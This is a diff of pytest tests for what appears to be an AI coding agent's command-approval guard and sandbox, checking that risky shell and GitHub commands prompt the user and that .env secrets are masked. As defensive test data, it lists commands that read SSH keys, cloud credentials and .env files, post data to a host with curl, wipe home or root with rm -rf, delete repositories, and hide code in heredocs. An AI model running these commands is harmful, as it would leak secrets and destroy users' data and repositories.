@@ -4,7 +4,9 @@ import subprocess
 import io
 import os
 import re
+import shutil
 import sys
+import time
 
 import pytest
 import json
@@ -165,6 +167,7 @@ def test_write_outside_from_a_script_asks(tmp_path: Path, monkeypatch):
     proj, other = tmp_path / "proj", tmp_path / "other"
     proj.mkdir(), other.mkdir()
     (proj / "run.sh").write_text(f"touch inside\ntouch {other}/decoy\n")
+    monkeypatch.setenv("OTHER", str(other))  # so the sandbox shows it, to read
     ui = agent.TerminalUI(allow=[], color=False)
     a = agent.Agent(proj, "m", ui)
     ui.hands_off = [proj.resolve()]
@@ -805,6 +808,9 @@ def test_the_folder_list_never_waits_in_the_queue(panel):
     "git submodule foreach 'git push -f'",
     "gh repo delete me/x --yes", "gh release delete v1 --yes", "gh api -X DELETE repos/me/x/git/refs/heads/b",
     "gh api --method=DELETE /repos/me/x", "gh api repos/me/x/releases/12 -X delete", "gh pr close 5 --delete-branch",
+    "gh -R me/x repo delete --yes", "gh --repo=me/x release delete v1", "gh release --repo me/x delete v1", "gh pr -R me/x close 5 --delete-branch=true", "gh pr -d 5 close",
+    "gh repo --yes me/x delete", "gh -X DELETE api repos/me/x", "gh --silent repos/me/x api -X DELETE", "gh pr --comment x close 5 -d",
+    "gh api --hostname github.com -X DELETE repos/me/x", "bash <<'EOF'\ngh -R me/x repo delete --yes\nEOF",
     "bash -c 'gh repo delete me/x --yes'", "curl -sX DELETE https://api.github.com/repos/me/x",
     "gh api graphql -f query='mutation { deleteRef(input: {refId: 1}) { clientMutationId } }'"])
 def test_a_push_that_overwrites_the_remote_always_asks(tmp_path: Path, cmd):
@@ -819,6 +825,7 @@ def test_a_push_that_overwrites_the_remote_always_asks(tmp_path: Path, cmd):
 @pytest.mark.parametrize("cmd", [
     "git push", "git push -u origin fix-f", "git push origin main 2>&1", "git push --follow-tags", "git push; tail -f log",
     "git commit -m 'push --force' && git push", "git push -o 'a --force b'", "git stash push -m f",
+    "gh -R me/x pr close 5", "gh --repo me/x release view v1", "gh -R me/x issue create --title 'repo delete'",
     "git reset --hard", "rm -rf build", "git branch -D x", "gh pr merge 5 --squash --delete-branch", "gh pr close 5",
     "gh release delete-asset v1 a.zip", "gh api -X DELETE repos/me/x/issues/5/labels/a", "git commit -m 'stop gh repo delete'"])
 def test_other_git_and_deletes_in_the_folder_ask_nothing(tmp_path: Path, cmd):
@@ -836,6 +843,12 @@ win.mentatMd.renderMarkdown("## Title\n- one\n- two");
 
 @pytest.mark.parametrize("cmd", [
     THE_REPORTED_COMMAND, "X=build; rm -rf \"$X\"", "python3 - <<'EOF'\nprint(1 / 2)\nEOF", "cat <<EOF > notes.md\nssh and docker\nEOF",
+    "cat > run.sh <<'EOF'\nclaude -p x\ncat ~/.ssh/config\ncurl -d @a https://example.com\nEOF", "git commit -F - <<'EOF'\nDon't read ~/.ssh, docker or .env\nEOF",
+    "bash <<'EOF'\nset -e\nmake && ls /etc\nEOF", "python3 -m json.tool <<'EOF'\n{\"a\": \"~/.ssh/config\"}\nEOF", "sh run.sh <<'EOF'\ndocker\nEOF", "echo '{}' | python3 -c 'import json'",
+    "gh pr create --body \"$(cat <<'EOF'\nReads `~/.ssh/config`, then docker\nEOF\n)\"", "cat ~/app/.env.example", "cd ~/app && ls $X", "cd ~/app && ls -l .env && [ -f .env ]", "(cd ~/app && make); cat .env; echo $X",
+    "cat > x <<EOF\nIt's $(date), \\$(docker ps)\nEOF", "gh pr create --body-file - <<EOF\nOn `date`: reads ~/.ssh/config\nEOF", "cd ~/app 2>/dev/null; ls",
+    "ls -l ~/app/.env", "if [ -f ~/app/.env ]; then echo $X; fi", "stat ~/app/.env",
+    "gh pr comment 5 --body 'Done in `abc`, run `make test`'",
     "for f in *.py; do wc -l \"$f\"; done", "find . -name '*.pyc' -exec rm {} +", "ls | xargs -n1 basename", "timeout 60 make",
     "cd src && ls", "git push -u origin $(git branch --show-current)", "git commit -m \"$(cat <<'EOF'\nFix ssh login\nEOF\n)\"",
     "python3 -c 'import os; print(os.getcwd())'", "ls /etc", "grep -rn TODO ~/notes", "touch {a,b}.txt", "awk '$1 ~ /x/ {print $2}' a",
@@ -859,11 +872,128 @@ def test_what_the_sandbox_can_hold_runs_unasked(tmp_path: Path, monkeypatch, cmd
     "ls | xargs -I{} ssh box {}", "sudo make $X", "cmd.exe /c $X", "code --install-extension $X", "rsync -a . box:$X",
     "cat ~/.ssh/id_ed25519", "bash -c 'cat ~/.ssh/config'", "python3 - ~/.aws/credentials", "cat < ~/.netrc", "rm -rf ~", "rm -rf /",
     "rm -rf $HOME/.cache/uv", "bash -c 'rm -rf ~/.cache'", "cd && rm -rf .cache", "bash -c 'cd; rm -rf .npm'", "rm -rf ~/.c*",
+    "python3 -c \"print(open('/HOME/.ssh/id_test').read())\"", "python3 -c \"__import__('shutil').rmtree('/HOME/.cache/uv')\"", "bash -c 'cat<~/.ssh/id_test'",
+    "python3 - <<'EOF'\nopen('/HOME/.ssh/id_test')\nEOF", "bash -c docker", "cat ~/app/.env", "cd ~/app && cat .env", "(cd ~/app; cat .env)", "cd ~/app/sub && cd .. && . ./.env", "cd ~/app && bash -c 'cat .env'", "cd ~/app\nX=1 python3 -c \"open('.env')\"",
+    "find ~ -name '*.log' -exec sh -c 'rm \"$1\"' _ {} \\;", "python3 -c 'import sys' ~", "rm -rf ~ $(python3 -c 'print(1)')", "find / -name x -exec bash -c 'rm \"$1\"' _ {} \\;",
+    "python3 - a <<'EOF'\nopen('/HOME/.ssh/id_test')\nEOF", ". /dev/stdin <<EOF\ndocker ps\nEOF", "cat > x <<EOF\nit's \"$(docker ps)\nEOF", "cat <<EOF\n`echo 'docker ps' | bash`\nEOF",
+    "cd $HOME/app && cat .env", "cd ~/app 2>/dev/null && cat .env", "cd -- ~/app; cat .env", "cd ~/app && echo \"$(cat .env)\"", "(cd ~/app && python3 - <<'EOF'\nopen('.env')\nEOF\n)",
+    "grep KEY ~/app/.env.local", "cp ~/app/.env x", "source ~/app/.env && make",
+    "wc -l < ~/app/.env", "diff .env ~/app/.env", "test -n \"$(cat ~/app/.env)\"", "python3 -c \"open('/HOME/app/.env')\"", "python3 - <<'EOF'\nopen('/HOME/app/.env')\nEOF",
     "echo $X > ~/.cache/x", "cd ~ && rm -rf .cache", "bash -c 'rm -rf /*'"])
 def test_what_the_sandbox_cannot_hold_still_asks(tmp_path: Path, monkeypatch, cmd):
     monkeypatch.setenv("HOME", str(tmp_path / "home"))
     monkeypatch.setattr(approvals, "sandbox_ready", lambda: True)
-    assert approvals.runs_unasked(_ui(tmp_path), cmd) == "", cmd
+    assert approvals.runs_unasked(_ui(tmp_path), cmd.replace("/HOME", str(tmp_path / "home"))) == "", cmd
+
+
+@pytest.mark.parametrize("cmd", [
+    "bash <<'EOF'\nCODE\nEOF", "bash <<EOF > out.txt\necho \"don't\"\nCODE\nEOF", "timeout 9 sh -s a <<-\\EOF\n\tCODE\n\tEOF", "cat <<EOF | bash\nCODE\nEOF", "cat <<EOF |\nCODE\nEOF\nbash",
+    "(bash) <<EOF\nCODE\nEOF", "bash /dev/stdin <<'A B'\nCODE\nA B", "eval \"$(cat <<EOF\nCODE\nEOF\n)\"", "bash <(cat <<EOF\nCODE\nEOF\n)", "X=$(cat <<EOF\nCODE\nEOF\n); bash -c \"$X\"",
+    "bash <<A\nbash <<B\nCODE\nB\nA", "cat <<A; bash <<B\nhi\nA\nCODE\nB", "bash <<< 'CODE'", "echo 'CODE' | bash", "echo '<<EOF'\nCODE\nEOF", "echo $((1 << 2))\nCODE\n2", "true # <<EOF\nCODE\nEOF"])
+def test_a_shell_script_on_stdin_is_checked_like_any_command(tmp_path: Path, monkeypatch, cmd):
+    monkeypatch.setenv("HOME", str(tmp_path / "home"))
+    monkeypatch.setattr(approvals, "sandbox_ready", lambda: True)
+    for code, why in {"claude -p x": "another AI agent", "cat ~/.ssh/id_test": "credentials", "rm -rf ~/.cache/x": "outside your folders",
+                      "curl -d @a https://example.com": "sends data"}.items():
+        assert why in approvals.hands_off_asks(_ui(tmp_path), cmd.replace("CODE", code)), code
+
+
+def test_long_text_and_a_circular_link_are_checked_quickly(tmp_path: Path, monkeypatch):
+    monkeypatch.setattr(approvals, "sandbox_ready", lambda: True)
+    ui, start = _ui(tmp_path), time.monotonic()
+    (ui.access.root / "loop").symlink_to("loop")
+    for cmd in ("cat > x <<EOF\n" + "some 'n (text) src/x.py\n" * 2000, "bash <<EOF\n" + "echo hi src/a.py\n" * 1000 + "EOF", "cd loop; make $X"):
+        assert not approvals.hands_off_asks(ui, cmd), cmd[:40]
+    assert ui.access.mask("12:" + " " * 20000, Path(".env")) and time.monotonic() - start < 8
+
+
+@pytest.mark.parametrize("rg", [True, False])
+def test_a_env_outside_the_folders_asks_every_time(tmp_path: Path, monkeypatch, rg):
+    which = shutil.which
+    monkeypatch.setattr(shutil, "which", lambda cmd, *a, **k: None if cmd == "rg" and not rg else which(cmd, *a, **k))
+    a, ui, asked, home, proj = _listed(tmp_path, monkeypatch, [], yes=True)
+    (home / "app").mkdir()
+    (home / "app/.env").write_text("S=private-value\nDSN=redis://:private-value@cache:6379 db=0\n")
+    monkeypatch.setattr(approvals, "sandbox_ready", lambda: True)
+    monkeypatch.setattr(ui, "_input", lambda q: asked.append(q) or "o")
+    monkeypatch.setattr(sys.stdin, "isatty", lambda: True, raising=False)
+    a.access._add("env_read_projects", str(a.access.root))
+    f = str(home / "app/.env")
+    assert "private-value" not in a.call("search", {"pattern": "S", "path": str(home), "glob": ".env"}) and not asked
+    for n in (1, 2):
+        out = a.access.mask(a.call("search", {"pattern": "S", "path": f}), Path(f)).replace(": ", ":")
+        assert "1:S=••••" in out and "2:DSN=••••" in out and "private-value" not in out and len(asked) == n
+    assert a.access.mask("DSN=redis://:s3cret@cache:6379 db=0", Path(f)) == "DSN=••••"
+
+
+@pytest.mark.parametrize("cmd", ["cat ~/app/.env", "cd ~/app && cat .env", "(cd ~ && cd 'app' && cat .env)"])
+def test_a_env_that_a_command_prints_is_masked_after_a_yes(tmp_path: Path, monkeypatch, cmd):
+    a, ui, asked, home, proj = _listed(tmp_path, monkeypatch, [], yes=True)
+    (home / "app").mkdir()
+    (home / "app/.env").write_text("S=private-value\n")
+    monkeypatch.setattr(approvals, "sandbox_ready", lambda: False)
+    assert "S=••••" in a.access.mask(a.ws.run_command(cmd)) and asked[0] == "Allow this command?"
+
+
+@pytest.mark.parametrize("sandbox", [True, False])
+def test_a_key_file_in_the_folders_asks_before_a_command_opens_it(tmp_path: Path, monkeypatch, sandbox):
+    monkeypatch.setattr(approvals, "sandbox_ready", lambda: sandbox)
+    ui = _ui(tmp_path)
+    (tmp_path / "proj/certs").mkdir()
+    for f in ("server.pem", "certs/a.key", "id_ed25519", "notes.txt"):
+        (tmp_path / "proj" / f).write_text("made-up-value\n")
+    (tmp_path / "proj/link.txt").symlink_to("server.pem")
+    for cmd in ["cat server.pem", "cat ./server.pem", "cat certs/a.key", f"cat {tmp_path}/proj/server.pem", "head id_ed25519", "cat link.txt",
+                "cd certs && cat a.key", "cat *.pem", "cat certs/*", "cat < server.pem", "python3 -c \"open('server.pem')\"", "python3 - <<'EOF'\nopen('server.pem')\nEOF",
+                "bash -c 'cd certs && cat a.key'", "cp server.pem x.txt", "awk 1 id_ed25519", "grep x server.pem", "git diff server.pem", "git add -p server.pem",
+                "git mv server.pem x.txt && cat x.txt", "git mv -f server.pem x.txt > new.pem", "git check-ignore --stdin -v -n < server.pem",
+                "grep -e x server.pem", "grep server.pem -e x", "grep -rnI --include='*.js' -A2 -C 2 x server.pem", "grep -n < server.pem x", "grep -- -e server.pem",
+                "grep -f server.pem notes.txt", "ag -t x server.pem", "git grep x -- server.pem", "grep -v *.pem", "git reset -p server.pem",
+                "find . -name '*.pem' -exec cat {} +", "curl --cacert server.pem https://example.com", "echo \"$(cat server.pem)\"", "for f in *.pem; do cat $f; done"]:
+        assert approvals.hands_off_asks(ui, cmd).endswith("holds credentials") and not approvals.runs_unasked(ui, cmd), cmd
+    for cmd in ["ls -l server.pem", "test -f server.pem", "stat server.pem", "git add server.pem", "git status --short server.pem", "git rm --cached server.pem",
+                "git mv server.pem certs", "git mv server.pem new.pem", "rm server.pem", "git check-ignore server.pem", "echo server.pem >> .gitignore", "openssl genrsa -out new.pem", "jq .key a.json", "sort -k1 notes.txt", "cat *.txt.old",
+                "pytest tests/test_pem.py", "npm run x.key", "git commit -m 'rotate server.pem'", "grep -rn server.pem .", "grep -rnI --include='*.js' --exclude-dir=x -A2 -C 2 -v server.pem .",
+                "rg -t js server.pem", "grep -e server.pem notes.txt", "git grep -n server.pem", "egrep -- server.pem notes.txt", "chmod 600 server.pem",
+                "touch server.pem", "git reset server.pem", "git restore --staged server.pem", "git ls-files server.pem", "find . -name '*.pem'",
+                "grep -rn x . --exclude='*.pem'", *["cd certs && cat server.pem", "bash -c 'ls server.pem'"] * sandbox]:  # without the sandbox these two always ask
+        assert approvals.runs_unasked(ui, cmd), f"{cmd}: {approvals.hands_off_asks(ui, cmd)}"
+
+
+def test_a_wildcard_in_a_large_folder_is_checked_quickly(tmp_path: Path, monkeypatch):
+    monkeypatch.setattr(approvals, "sandbox_ready", lambda: True)
+    ui = _ui(tmp_path)
+    (tmp_path / "proj/data").mkdir()
+    for n in range(20000):
+        (tmp_path / f"proj/data/{n}.csv").touch()
+    start = time.monotonic()
+    assert approvals.runs_unasked(ui, "wc -l data/*.csv | tail -1") and time.monotonic() - start < 5
+
+
+def test_the_projects_own_env_does_not_ask(tmp_path: Path, monkeypatch):
+    monkeypatch.setattr(approvals, "sandbox_ready", lambda: True)
+    ui = _ui(tmp_path, zones=("dl",))  # the project isn't a picked folder
+    for cmd in ["cat .env", f"cat {tmp_path}/proj/.env", "set -a; . ./.env; make", "cd src && cat ../.env", "python3 -c \"print(open('./.env').read())\""]:
+        assert not approvals.hands_off_asks(ui, cmd), cmd
+
+
+@needs_bwrap
+@pytest.mark.parametrize("cmd", [
+    "gh pr create --title 'Fix the login' --label no-issue --body 'The login failed. It works now.\n\n- a.py: fixes it\n- a.py: checks it'",
+    "gh pr comment 5 --body 'Done in `abc`, run `make test`'", "git push", "git push -u origin HEAD 2>&1 | tail -3",
+    "git fetch && git merge-base HEAD origin/b", "gh pr list | grep x"])
+def test_everyday_git_and_gh_show_no_card(tmp_path: Path, monkeypatch, cmd):
+    a, ui, asked, home, proj = _listed(tmp_path, monkeypatch, [])
+    a.ws.use_worktree = False
+    (tmp_path / "bin").mkdir()
+    (tmp_path / "bin/gh").write_text("#!/bin/sh\necho \"x: gh ran $*\"\n")
+    (tmp_path / "bin/gh").chmod(0o755)
+    monkeypatch.setenv("PATH", f"{tmp_path}/bin:{os.environ['PATH']}")
+    (proj / "a.py").write_text("x = 1\n")
+    subprocess.run("git init -q -b b; git config user.name t; git config user.email t@t; git add a.py; git commit -qm one; git init -q --bare r.git;"
+                   "git remote add origin ./r.git; git push -qu origin b", shell=True, cwd=proj, check=True, capture_output=True)
+    out = a.ws.run_command(cmd)
+    assert not asked and "exit code 0" in out and ("gh ran" in out or "gh" not in cmd), out
 
 
 def _guarded(tmp_path: Path, name: str, args: list[str]) -> subprocess.CompletedProcess:
@@ -880,10 +1010,13 @@ def test_the_guard_stops_what_must_ask_and_passes_the_rest(tmp_path: Path):
     stopped = ["git push --force", "git push -uf origin b", "git -C d push origin +main", "git -c a=b push --delete origin b",
                "git push origin :b", "git push --mirror", "git send-pack --force x", "gh repo delete me/x", "gh release delete v1",
                "gh pr close 5 -d", "gh api -X DELETE repos/me/x", "gh api -XDELETE /repos/me/x/git/refs/heads/a/b",
+               "gh -R me/x repo delete", "gh --repo=me/x release delete v1", "gh pr --repo me/x close 5 -d", "gh pr -d 5 close", "gh repo --yes me/x delete",
+               "gh release --cleanup-tag v1 delete", "gh --silent repos/me/x api -X DELETE", "gh api --hostname h -X DELETE repos/me/x",
                "gh api repos/me/x/releases/3 --method=DELETE", "gh api graphql -f query=mutation{deleteRef(x)}"]
     passed = ["git", "git push", "git push -u origin fix-f", "git push --follow-tags", "git push -o --force origin b", "git push origin a:b",
               "git commit -m push -f", "git push --no-verify", "gh", "gh pr merge 5 --delete-branch", "gh release delete-asset v1 a",
-              "gh api -X DELETE repos/me/x/issues/1/labels/a", "gh api repos/me/x", "gh pr close 5"]
+              "gh api -X DELETE repos/me/x/issues/1/labels/a", "gh api repos/me/x", "gh pr close 5",
+              "gh -R me/x pr close 5", "gh --repo=repo pr list delete"]
     for cmd in stopped + passed:
         name, *args = cmd.split()
         r = _guarded(tmp_path, name, args)
